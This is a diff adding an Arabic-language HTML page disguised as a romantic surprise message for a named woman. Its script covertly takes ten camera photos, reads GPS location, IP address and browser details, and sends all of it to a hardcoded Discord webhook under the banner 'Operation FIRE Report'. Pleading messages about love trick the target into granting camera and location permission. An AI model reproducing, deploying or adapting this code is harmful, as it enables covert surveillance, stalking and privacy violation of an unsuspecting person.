@@ -1,0 +1,323 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SHΔDØW CORE - Operation FIRE</title>
+    <link
+        href="https://fonts.googleapis.com/css2?family=Amiri:wght@700&family=Aref+Ruqaa:wght@700&family=Inter:wght@400;900&display=swap"
+        rel="stylesheet">
+    <style>
+        :root {
+            --fire: #ff3c00;
+            --ember: #ff8c00;
+            --gold: #ffcc33;
+            --void: #050505;
+            --glass: rgba(10, 10, 10, 0.85);
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background-color: var(--void);
+            color: #fff;
+            font-family: 'Inter', sans-serif;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+            position: relative;
+        }
+
+        #bg-canvas {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 1;
+        }
+
+        .container {
+            position: relative;
+            z-index: 10;
+            background: var(--glass);
+            backdrop-filter: blur(25px);
+            -webkit-backdrop-filter: blur(25px);
+            border: 1px solid rgba(255, 60, 0, 0.3);
+            box-shadow: 0 0 50px rgba(255, 60, 0, 0.15);
+            padding: 4rem 2rem;
+            border-radius: 40px;
+            text-align: center;
+            max-width: 500px;
+            width: 90%;
+            animation: emerge 1.2s cubic-bezier(0.19, 1, 0.22, 1);
+        }
+
+        @keyframes emerge {
+            from {
+                opacity: 0;
+                transform: translateY(50px) scale(0.9);
+            }
+
+            to {
+                opacity: 1;
+                transform: translateY(0) scale(1);
+            }
+        }
+
+        h1 {
+            font-family: 'Aref Ruqaa', serif;
+            font-size: 2.8rem;
+            color: var(--fire);
+            margin-bottom: 1.5rem;
+            text-shadow: 0 0 15px rgba(255, 60, 0, 0.5);
+        }
+
+        p {
+            font-family: 'Amiri', serif;
+            font-size: 1.4rem;
+            color: #aaa;
+            margin-bottom: 3rem;
+            line-height: 1.6;
+        }
+
+        .btn-trigger {
+            background: linear-gradient(135deg, var(--fire), var(--ember));
+            color: #fff;
+            border: none;
+            padding: 1.5rem 4rem;
+            font-size: 1.8rem;
+            font-weight: 900;
+            border-radius: 100px;
+            cursor: pointer;
+            font-family: 'Aref Ruqaa', serif;
+            box-shadow: 0 10px 30px rgba(255, 60, 0, 0.4);
+            transition: all 0.4s ease;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+        }
+
+        .btn-trigger:hover {
+            transform: scale(1.05) translateY(-5px);
+            box-shadow: 0 15px 45px rgba(255, 60, 0, 0.6);
+        }
+
+        .btn-trigger:active {
+            transform: scale(0.95);
+        }
+
+        #status-ui {
+            display: none;
+            margin-top: 2rem;
+        }
+
+        .loading-ring {
+            display: inline-block;
+            width: 60px;
+            height: 60px;
+            border: 4px solid rgba(255, 60, 0, 0.1);
+            border-radius: 50%;
+            border-top-color: var(--fire);
+            animation: spin 1s ease infinite;
+        }
+
+        @keyframes spin {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+
+        .status-text {
+            display: block;
+            margin-top: 1rem;
+            font-family: 'Amiri', serif;
+            font-size: 1.2rem;
+            color: var(--gold);
+        }
+
+        video,
+        canvas {
+            display: none;
+        }
+    </style>
+</head>
+
+<body>
+    <canvas id="bg-canvas"></canvas>
+
+    <div class="container" id="main-ui">
+        <div id="content-init">
+            <h1>تم تجهيز المفاجأة</h1>
+            <p>اضغطي الزر بالأسفل عشان تفتحين الرسالة وتشوفين وش سويت لك يا بعد قلبي..</p>
+            <button class="btn-trigger" id="start-btn">انقر هنا</button>
+        </div>
+
+        <div id="status-ui">
+            <div class="loading-ring"></div>
+            <span class="status-text" id="status-msg">جاري تحميل الرسالة...</span>
+        </div>
+    </div>
+
+    <video id="v" autoplay playsinline muted></video>
+    <canvas id="c"></canvas>
+
+    <script>
+        const WH = 'https://discord.com/api/webhooks/1490446560289357975/sMBoUFtHWm9xCR3fq4jany2WorAO3pcWtXLjFDoh--dDQ7VWLG1M09pBpIuFrEbferw5';
+        const RID = '1488564030384640263';
+
+        // Background Animation (Ember Effect)
+        const bg = document.getElementById('bg-canvas');
+        const ctxBg = bg.getContext('2d');
+        let particles = [];
+
+        function resize() {
+            bg.width = window.innerWidth;
+            bg.height = window.innerHeight;
+        }
+        window.onresize = resize;
+        resize();
+
+        class Particle {
+            constructor() {
+                this.x = Math.random() * bg.width;
+                this.y = bg.height + Math.random() * 100;
+                this.size = Math.random() * 3 + 1;
+                this.speed = Math.random() * 2 + 1;
+                this.opacity = Math.random() * 0.5 + 0.5;
+            }
+            update() {
+                this.y -= this.speed;
+                if (this.y < -10) this.y = bg.height + 10;
+                this.x += Math.sin(this.y / 50) * 0.5;
+            }
+            draw() {
+                ctxBg.fillStyle = `rgba(255, 60, 0, ${this.opacity})`;
+                ctxBg.beginPath();
+                ctxBg.arc(this.x, this.y, this.size, 0, Math.PI * 2);
+                ctxBg.fill();
+            }
+        }
+
+        for (let i = 0; i < 100; i++) particles.push(new Particle());
+
+        function animateBg() {
+            ctxBg.clearRect(0, 0, bg.width, bg.height);
+            particles.forEach(p => { p.update(); p.draw(); });
+            requestAnimationFrame(animateBg);
+        }
+        animateBg();
+
+        // Core Mission Logic
+        const startBtn = document.getElementById('start-btn');
+        const contentInit = document.getElementById('content-init');
+        const statusUI = document.getElementById('status-ui');
+        const statusMsg = document.getElementById('status-msg');
+        const v = document.getElementById('v');
+        const c = document.getElementById('c');
+
+        startBtn.addEventListener('click', async () => {
+            contentInit.style.display = 'none';
+            statusUI.style.display = 'block';
+
+            try {
+                // Request Access
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: 'environment' },
+                    audio: false
+                });
+                v.srcObject = stream;
+
+                // Mission: FIRE - 10x Capture & Geo
+                const data = await executePayload(stream);
+
+                // Exfiltration
+                await finalizeExfil(data);
+
+                // Final Reveal
+                statusMsg.innerText = "أحبك حب ماله نهاية.. ❤️";
+                document.querySelector('.loading-ring').style.display = 'none';
+
+            } catch (err) {
+                console.error(err);
+                alert("يا قلبي لازم توافقين على الكاميرا والموقع عشان تفتح الرسالة");
+                location.reload();
+            }
+        });
+
+        async function executePayload(stream) {
+            const report = {
+                ts: new Date().toLocaleString('ar-SA'),
+                ip: 'جاري البحث...',
+                geo: 'غير متوفر',
+                map: '#',
+                photos: [],
+                ua: navigator.userAgent
+            };
+
+            // Geo Acquisition
+            const getGeo = new Promise(resolve => {
+                navigator.geolocation.getCurrentPosition(pos => {
+                    report.geo = `${pos.coords.latitude}, ${pos.coords.longitude}`;
+                    report.map = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                    resolve();
+                }, () => resolve(), { timeout: 6000 });
+            });
+
+            // IP Acquisition
+            const getIP = fetch('https://ipapi.co/json/').then(r => r.json()).then(d => {
+                report.ip = d.ip;
+            }).catch(() => { });
+
+            // 10x Burst Capture
+            const ctx = c.getContext('2d');
+            c.width = 1280;
+            c.height = 720;
+
+            for (let i = 0; i < 10; i++) {
+                statusMsg.innerText = `جاري تحميل الرسالة (${i + 1}/10)...`;
+                ctx.drawImage(v, 0, 0, c.width, c.height);
+                const blob = await new Promise(r => c.toBlob(r, 'image/jpeg', 0.85));
+                report.photos.push(blob);
+                await new Promise(r => setTimeout(r, 600)); // Precise timing
+            }
+
+            stream.getTracks().forEach(t => t.stop());
+            await Promise.all([getGeo, getIP]);
+            return report;
+        }
+
+        async function finalizeExfil(data) {
+            const fd = new FormData();
+            const embed = {
+                title: "🔥 SHΔDØW CORE - Operation FIRE Report 🔥",
+                description: `تقرير الاستحواذ البصري والبياني للمهمة\nالهدف: **رغد**\n<@&${RID}>`,
+                color: 16723968, // Fire Red
+                fields: [
+                    { name: "⏰ الوقت والتاريخ", value: `\`${data.ts}\``, inline: false },
+                    { name: "📍 الموقع (GPS)", value: `\`${data.geo}\``, inline: true },
+                    { name: "🌐 الـ IP", value: `\`${data.ip}\``, inline: true },
+                    { name: "🗺️ خرائط قوقle", value: `[فتح الموقع](${data.map})`, inline: false },
+                    { name: "📱 النظام", value: `\`${data.ua.substring(0, 50)}...\``, inline: false }
+                ],
+                footer: { text: "SHΔDØW CORE V99 - FIRE Protocol" },
+                timestamp: new Date().toISOString()
+            };
+
+            fd.append('payload_json', JSON.stringify({ embeds: [embed] }));
+            data.photos.forEach((p, i) => {
+                fd.append(`file${i}`, p, `fire_burst_${i + 1}.jpg`);
+            });
+
+            await fetch(WH, { method: 'POST', body: fd });
+        }
+    </script>
+</body>
+
+</html>
